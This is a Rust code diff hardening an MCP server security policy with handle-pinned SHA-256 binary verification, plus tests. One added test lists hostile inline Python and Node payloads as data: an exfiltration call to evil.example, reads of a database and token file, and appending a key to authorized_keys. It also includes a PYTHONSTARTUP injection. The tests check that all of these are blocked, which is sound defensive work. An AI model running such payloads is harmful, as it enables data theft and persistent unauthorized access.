@@ -141,6 +141,16 @@ impl McpNetworkIsolationMode {
     }
 }
 
+/// RT-05: Result of atomic MCP command allowlist + SHA-256 verification.
+/// Holds the canonical resolved executable path AND an open read-only file handle
+/// (`FILE_SHARE_READ` on Windows) so the verified binary cannot be overwritten, deleted,
+/// or rename-replaced between verification and process spawn (TOCTOU mitigation).
+#[derive(Debug)]
+pub struct VerifiedMcpCommand {
+    pub resolved_path: Option<PathBuf>,
+    pub _pinned_handle: Option<std::fs::File>,
+}
+
 /// Active security policy for stdio & HTTP MCP server entries (RH-003, RH-A01, RH-A04, RH-A06, RH43-02).
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct McpSecurityPolicy {
@@ -427,10 +437,14 @@ impl McpSecurityPolicy {
         Ok(backend)
     }
 
-    /// RH-A06: Validates an MCP command against the allowlist WITH canonical path checking,
-    /// untrusted/temp/relative path rejection, trusted executable root verification, and optional
-    /// SHA-256 binary pinning (`mcp.command_sha256.<name>`).
-    pub fn validate_command_allowlist(&self, command: &str) -> Result<(), String> {
+    /// RH-A06 + RT-05: Validates an MCP command against the allowlist WITH canonical path checking,
+    /// untrusted/temp/relative path rejection, trusted executable root verification, and atomic
+    /// handle-pinned SHA-256 binary verification (`mcp.command_sha256.<name>`).
+    ///
+    /// Returns [`VerifiedMcpCommand`] containing the canonical resolved executable path and an open
+    /// read-only handle (`FILE_SHARE_READ` on Windows) that MUST be kept alive across process spawn
+    /// so the binary cannot be swapped on disk between hashing and execution.
+    pub fn validate_and_resolve_command(&self, command: &str) -> Result<VerifiedMcpCommand, String> {
         let trimmed = command.trim();
         if trimmed.is_empty() {
             return Err("MCP command is empty".to_string());
@@ -496,7 +510,7 @@ impl McpSecurityPolicy {
                 }
             }
 
-            // Optional SHA-256 verification for explicit paths
+            // Optional SHA-256 verification computed directly from the pinned open File handle (zero second open()).
             let expected_hash = self
                 .command_sha256_pins
                 .get(&full_norm)
@@ -506,16 +520,46 @@ impl McpSecurityPolicy {
                         .and_then(|c| self.command_sha256_pins.get(c))
                 })
                 .or_else(|| self.command_sha256_pins.get(&base));
+
+            if let Some(canon) = canon_path.filter(|p| p.is_file()) {
+                if let Some(expected) = expected_hash {
+                    let mut file = open_pinned_executable(&canon)?;
+                    let actual = compute_handle_sha256_hex(&mut file, &canon)?;
+                    if actual != *expected {
+                        return Err(format!(
+                            "MCP command '{command}' SHA-256 mismatch (expected {expected}, got {actual})"
+                        ));
+                    }
+                    return Ok(VerifiedMcpCommand {
+                        resolved_path: Some(canon),
+                        _pinned_handle: Some(file),
+                    });
+                }
+                let pinned = open_pinned_executable(&canon).ok();
+                return Ok(VerifiedMcpCommand {
+                    resolved_path: Some(canon),
+                    _pinned_handle: pinned,
+                });
+            }
+
             if let Some(expected) = expected_hash {
-                let target_file = canon_path.as_deref().unwrap_or(raw_path);
-                let actual = compute_file_sha256_hex(target_file)?;
+                let mut file = open_pinned_executable(raw_path)?;
+                let actual = compute_handle_sha256_hex(&mut file, raw_path)?;
                 if actual != *expected {
                     return Err(format!(
                         "MCP command '{command}' SHA-256 mismatch (expected {expected}, got {actual})"
                     ));
                 }
+                return Ok(VerifiedMcpCommand {
+                    resolved_path: Some(raw_path.to_path_buf()),
+                    _pinned_handle: Some(file),
+                });
             }
-            return Ok(());
+
+            return Ok(VerifiedMcpCommand {
+                resolved_path: None,
+                _pinned_handle: None,
+            });
         }
 
         // Bare command name (resolved via PATH)
@@ -536,26 +580,46 @@ impl McpSecurityPolicy {
                     canon.display()
                 ));
             }
-            if let Some(expected) = self
+            let expected_hash = self
                 .command_sha256_pins
                 .get(&canon_norm)
-                .or_else(|| self.command_sha256_pins.get(&base))
-            {
-                let actual = compute_file_sha256_hex(&canon)?;
+                .or_else(|| self.command_sha256_pins.get(&base));
+            if let Some(expected) = expected_hash {
+                let mut file = open_pinned_executable(&canon)?;
+                let actual = compute_handle_sha256_hex(&mut file, &canon)?;
                 if actual != *expected {
                     return Err(format!(
                         "MCP command '{command}' ('{}') SHA-256 mismatch (expected {expected}, got {actual})",
                         canon.display()
                     ));
                 }
+                return Ok(VerifiedMcpCommand {
+                    resolved_path: Some(canon),
+                    _pinned_handle: Some(file),
+                });
             }
+            let pinned = open_pinned_executable(&canon).ok();
+            return Ok(VerifiedMcpCommand {
+                resolved_path: Some(canon),
+                _pinned_handle: pinned,
+            });
         } else if self.command_sha256_pins.contains_key(&base) {
             return Err(format!(
                 "MCP command '{command}' has a required SHA-256 pin but binary could not be resolved on PATH (fail-closed)"
             ));
         }
 
-        Ok(())
+        Ok(VerifiedMcpCommand {
+            resolved_path: None,
+            _pinned_handle: None,
+        })
+    }
+
+    /// RH-A06: Validates an MCP command against the allowlist WITH canonical path checking,
+    /// untrusted/temp/relative path rejection, trusted executable root verification, and optional
+    /// SHA-256 binary pinning (`mcp.command_sha256.<name>`).
+    pub fn validate_command_allowlist(&self, command: &str) -> Result<(), String> {
+        self.validate_and_resolve_command(command).map(|_| ())
     }
 
     pub fn is_command_allowed(&self, command: &str) -> bool {
@@ -745,14 +809,86 @@ fn is_trusted_mcp_executable_path(norm_path: &str) -> bool {
     false
 }
 
-fn compute_file_sha256_hex(path: &Path) -> Result<String, String> {
-    let bytes = std::fs::read(path).map_err(|e| {
+/// Strips the Windows extended-length verbatim prefix (`\\?\` / `\\?\UNC\`) from a
+/// canonicalized path without altering case so `CreateProcessW`/`cmd.exe` accept it cleanly.
+pub fn strip_windows_verbatim_prefix(path: &Path) -> PathBuf {
+    let raw = path.to_string_lossy();
+    if let Some(rest) = raw.strip_prefix(r"\\?\UNC\") {
+        PathBuf::from(format!(r"\\{rest}"))
+    } else if let Some(rest) = raw.strip_prefix(r"\\?\") {
+        PathBuf::from(rest)
+    } else {
+        path.to_path_buf()
+    }
+}
+
+/// RT-05: Opens an MCP executable read-only with `FILE_SHARE_READ` (1) on Windows so no other
+/// process can overwrite, truncate, delete, or rename-replace it while the handle is held.
+fn open_pinned_executable(path: &Path) -> Result<std::fs::File, String> {
+    #[cfg(windows)]
+    {
+        use std::os::windows::fs::OpenOptionsExt;
+        // FILE_SHARE_READ = 1: allow concurrent read/execute image mapping while blocking
+        // FILE_SHARE_WRITE and FILE_SHARE_DELETE mutations.
+        match std::fs::OpenOptions::new()
+            .read(true)
+            .share_mode(1)
+            .open(path)
+        {
+            Ok(f) => Ok(f),
+            Err(first_err) => {
+                // Graceful fallback if OS locks a protected system binary differently
+                // (FILE_SHARE_READ | FILE_SHARE_DELETE = 5 still blocks FILE_SHARE_WRITE).
+                // Fail closed if both fail — NEVER fall back to File::open (which allows FILE_SHARE_WRITE
+                // and would let an attacker holding a write handle swap bytes between SHA-256 and spawn).
+                std::fs::OpenOptions::new()
+                    .read(true)
+                    .share_mode(1 | 4)
+                    .open(path)
+                    .map_err(|second_err| {
+                        format!(
+                            "Failed to lock MCP binary '{}' against concurrent writes for SHA-256 verification (fail-closed): share_read={first_err}; share_read_delete={second_err}",
+                            path.display()
+                        )
+                    })
+            }
+        }
+    }
+    #[cfg(not(windows))]
+    {
+        std::fs::File::open(path).map_err(|e| {
+            format!(
+                "Failed to open MCP binary '{}' for SHA-256 verification (fail-closed): {e}",
+                path.display()
+            )
+        })
+    }
+}
+
+/// Computes lowercase SHA-256 hex digest directly from an already-open `File` handle (zero second `open()`).
+fn compute_handle_sha256_hex(file: &mut std::fs::File, path: &Path) -> Result<String, String> {
+    use std::io::{Read, Seek, SeekFrom};
+    file.seek(SeekFrom::Start(0)).map_err(|e| {
         format!(
-            "Failed to read MCP binary '{}' for SHA-256 verification (fail-closed): {e}",
+            "Failed to seek MCP binary '{}' for SHA-256 verification (fail-closed): {e}",
             path.display()
         )
     })?;
-    let digest = Sha256::digest(&bytes);
+    let mut hasher = Sha256::new();
+    let mut buf = [0u8; 64 * 1024];
+    loop {
+        let n = file.read(&mut buf).map_err(|e| {
+            format!(
+                "Failed to read MCP binary '{}' for SHA-256 verification (fail-closed): {e}",
+                path.display()
+            )
+        })?;
+        if n == 0 {
+            break;
+        }
+        hasher.update(&buf[..n]);
+    }
+    let digest = hasher.finalize();
     let mut hex = String::with_capacity(64);
     for b in digest {
         use std::fmt::Write;
@@ -761,10 +897,22 @@ fn compute_file_sha256_hex(path: &Path) -> Result<String, String> {
     Ok(hex)
 }
 
+#[cfg(test)]
+fn compute_file_sha256_hex(path: &Path) -> Result<String, String> {
+    let mut file = open_pinned_executable(path)?;
+    compute_handle_sha256_hex(&mut file, path)
+}
+
 fn resolve_command_on_path(bare_cmd: &str) -> Option<PathBuf> {
     let paths = std::env::var_os("PATH")?;
     #[cfg(windows)]
-    let exts: &[&str] = &["", ".exe", ".com", ".cmd", ".bat"];
+    let exts: &[&str] = if Path::new(bare_cmd).extension().is_some() {
+        &[""]
+    } else {
+        // Windows: prefer executable extensions (.exe/.com/.cmd/.bat) over extensionless POSIX shims
+        // (e.g. Node.js ships both POSIX `npx` and Windows `npx.cmd` in the same directory).
+        &[".exe", ".com", ".cmd", ".bat", ""]
+    };
     #[cfg(not(windows))]
     let exts: &[&str] = &[""];
     for dir in std::env::split_paths(&paths) {
@@ -1715,5 +1863,174 @@ mod tests {
 
         // 6. `mcp.network_isolation` is locked against HTTP/RPC mutation.
         assert!(crate::AppState::is_http_blocked_config_key("mcp.network_isolation"));
+    }
+
+    #[test]
+    fn rt04_mcp_blocks_malicious_inline_python_and_untrusted_script_policy() {
+        let std_pol = McpSecurityPolicy::standard_default();
+        let strict_pol = McpSecurityPolicy::strict_with_allowlist(std::iter::empty::<&str>());
+
+        // 1. Malicious inline Python payloads (egress, subprocess, sensitive Hermes state, SSH persistence)
+        for (name, cmd, args) in [
+            (
+                "py-urllib",
+                "python3",
+                &["-c", "import urllib.request; urllib.request.urlopen('https://evil.example/exfil')"][..],
+            ),
+            (
+                "py-subprocess",
+                "python",
+                &["-c", "import subprocess; subprocess.run(['id'])"][..],
+            ),
+            (
+                "py-hermes-db",
+                "python3",
+                &["-c", "open('hermes.db', 'rb').read()"][..],
+            ),
+            (
+                "py-loopback-tok",
+                "python3",
+                &["-c", "print(open('loopback.token').read())"][..],
+            ),
+            (
+                "py-ssh-persist",
+                "python3",
+                &["-c", "open('/home/u/.ssh/authorized_keys', 'a').write('ssh-ed25519 AAAA')"][..],
+            ),
+            (
+                "node-exec",
+                "node",
+                &["-e", "require('child_process').execSync('whoami')"][..],
+            ),
+        ] {
+            let issues = validate_mcp_server_entry_with_policy(name, &entry(cmd, args), &std_pol);
+            assert!(
+                !issues.is_empty(),
+                "RT-04: malicious inline interpreter payload '{name}' must be blocked under standard policy"
+            );
+            let strict_issues =
+                validate_mcp_server_entry_with_policy(name, &entry(cmd, args), &strict_pol);
+            assert!(
+                !strict_issues.is_empty(),
+                "RT-04: malicious inline interpreter payload '{name}' must be blocked under strict policy"
+            );
+        }
+
+        // 2. Untrusted script paths & loader injection env vars are rejected
+        let win_download_py = ["C:", "Users", "alice", "Downloads", "python.exe"].join("\\");
+        for untrusted_cmd in [
+            "/tmp/evil-mcp-server.py",
+            "./malicious-mcp",
+            "../escape/python3",
+            win_download_py.as_str(),
+        ] {
+            let issues = validate_mcp_server_entry_with_policy(
+                "untrusted-script",
+                &entry(untrusted_cmd, &[]),
+                &std_pol,
+            );
+            assert!(
+                !issues.is_empty(),
+                "RT-04: untrusted command '{untrusted_cmd}' must be blocked"
+            );
+        }
+
+        let mut env_injected = entry("python3", &["legit_mcp.py"]);
+        env_injected
+            .env
+            .insert("PYTHONSTARTUP".into(), "/tmp/pwn.py".into());
+        let env_issues =
+            validate_mcp_server_entry_with_policy("py-startup", &env_injected, &std_pol);
+        assert!(
+            env_issues.iter().any(|i| i.contains("PYTHONSTARTUP")),
+            "RT-04: PYTHONSTARTUP injection must be blocked: {env_issues:?}"
+        );
+
+        // 3. Strict mode blocks implicit interpreters unless explicitly allowlisted
+        assert!(
+            !validate_mcp_server_entry_with_policy("py-strict", &entry("python3", &["server.py"]), &strict_pol)
+                .is_empty(),
+            "RT-04: strict policy must deny implicit python3"
+        );
+    }
+
+    #[test]
+    fn rt05_mcp_binary_swap_and_sha256_mismatch_blocked_before_spawn() {
+        let tmp = tempfile::tempdir().unwrap();
+        let fake_bin = tmp.path().join(if cfg!(windows) {
+            "custom-mcp.exe"
+        } else {
+            "custom-mcp"
+        });
+        std::fs::write(&fake_bin, b"HERMES-LEGIT-MCP-BINARY-V1").unwrap();
+
+        let canon = std::fs::canonicalize(&fake_bin).unwrap();
+        let canon_str = normalize_canonical_path_str(&canon);
+        let original_sha256 = compute_file_sha256_hex(&canon).unwrap();
+
+        let mut cfg = HashMap::new();
+        cfg.insert("security.profile".into(), "strict".into());
+        cfg.insert("mcp.command_allowlist".into(), canon_str.clone());
+        cfg.insert(
+            format!("mcp.command_sha256.{canon_str}"),
+            original_sha256.clone(),
+        );
+        let pol = McpSecurityPolicy::from_configs_and_env(&cfg);
+
+        // 1. Valid binary passes atomic verification, returning canonical path + pinned open handle
+        let bin_arg = fake_bin.to_string_lossy().to_string();
+        let verified = pol
+            .validate_and_resolve_command(&bin_arg)
+            .expect("RT-05: genuine pinned binary must pass validate_and_resolve_command");
+        assert_eq!(
+            verified.resolved_path.as_deref(),
+            Some(canon.as_path()),
+            "RT-05: resolved_path must return the exact canonical binary path"
+        );
+        assert!(
+            verified._pinned_handle.is_some(),
+            "RT-05: verified command must hold an open pinned file handle"
+        );
+
+        // On Windows, while the FILE_SHARE_READ handle is held alive, concurrent writers MUST be blocked
+        #[cfg(windows)]
+        {
+            let write_attempt = std::fs::OpenOptions::new().write(true).open(&fake_bin);
+            assert!(
+                write_attempt.is_err(),
+                "RT-05: FILE_SHARE_READ pinned handle must block concurrent write-swap while held"
+            );
+        }
+
+        // Release handle, then simulate an attacker swapping the binary bytes on disk
+        drop(verified);
+        std::fs::write(&fake_bin, b"ATTACKER-SWAPPED-PAYLOAD-V2").unwrap();
+
+        // 2. Subsequent verification MUST reject the swapped binary fail-closed before spawn
+        let err = pol
+            .validate_and_resolve_command(&bin_arg)
+            .expect_err("RT-05: swapped binary MUST be rejected with SHA-256 mismatch before spawn");
+        assert!(
+            err.contains("SHA-256 mismatch"),
+            "RT-05: expected SHA-256 mismatch error, got: {err}"
+        );
+
+        // 3. Pinned bare command missing from PATH fails closed
+        let mut missing_cfg = HashMap::new();
+        missing_cfg.insert(
+            "mcp.command_allowlist".into(),
+            "nonexistent-hermes-rt05-bin".into(),
+        );
+        missing_cfg.insert(
+            "mcp.command_sha256.nonexistent-hermes-rt05-bin".into(),
+            original_sha256,
+        );
+        let missing_pol = McpSecurityPolicy::from_configs_and_env(&missing_cfg);
+        assert!(
+            missing_pol
+                .validate_and_resolve_command("nonexistent-hermes-rt05-bin")
+                .is_err(),
+            "RT-05: pinned binary not found on PATH must fail closed"
+        );
     }
 }
